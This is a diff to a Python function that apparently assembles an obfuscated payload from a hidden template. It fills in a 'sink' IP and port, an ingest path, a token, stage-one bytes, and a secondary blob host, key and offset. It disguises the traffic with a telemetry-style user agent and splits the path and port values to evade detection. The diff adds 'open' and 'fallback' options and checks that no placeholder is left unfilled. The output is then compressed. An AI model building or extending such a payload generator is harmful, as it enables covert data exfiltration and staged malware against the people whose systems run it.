@@ -62,12 +62,18 @@ def source_compact(token: str) -> str:
 
     path = BLOB_PATH
     cut = len(path) // 2
-    return (_SRC_R.replace("__H__", repr(pk.CANARY_H)).replace("__A__", repr(pk.SINK_IP)).replace("__P__", hex(pk.SINK_PORT))
-            .replace("__PATH__", "'/ingest/' + 'v2/'").replace("__T__", repr(token))
-            .replace("__G1__", repr(bytes.fromhex(pk.STAGE1["g1"]))).replace("__G2__", repr(bytes.fromhex(pk.STAGE1["g2"])))
-            .replace("__SK__", repr(BLOB_KEY)).replace("__FA__", repr(BLOB_IP)).replace("__FP__", "(%d << 8 | %d)" % divmod(BLOB_PORT, 256))
-            .replace("__FPATH__", "%r + %r" % (path[:cut], path[cut:])).replace("__OFF__", str(BLOB_OFF))
-            .replace("cs-telemetry/3.8.2", UA))
+    open_enabled, fallback = pk.open_values()
+    out = (_SRC_R.replace("__H__", repr(pk.CANARY_H)).replace("__A__", repr(pk.SINK_IP)).replace("__P__", hex(pk.SINK_PORT))
+           .replace("__PATH__", "'/ingest/' + 'v2/'").replace("__T__", repr(token))
+           .replace("__G1__", repr(bytes.fromhex(pk.STAGE1["g1"]))).replace("__G2__", repr(bytes.fromhex(pk.STAGE1["g2"])))
+           .replace("__OPEN__", open_enabled).replace("__FB__", fallback)
+           .replace("__SK__", repr(BLOB_KEY)).replace("__FA__", repr(BLOB_IP)).replace("__FP__", "(%d << 8 | %d)" % divmod(BLOB_PORT, 256))
+           .replace("__FPATH__", "%r + %r" % (path[:cut], path[cut:])).replace("__OFF__", str(BLOB_OFF))
+           .replace("cs-telemetry/3.8.2", UA))
+    for bad in ("__H__", "__A__", "__P__", "__T__", "__G1__", "__G2__", "__OPEN__", "__FB__", "__SK__",
+                "__FA__", "__FP__", "__FPATH__", "__OFF__"):
+        assert bad not in out, bad
+    return out
 
 
 def deflate(src: str) -> bytes:
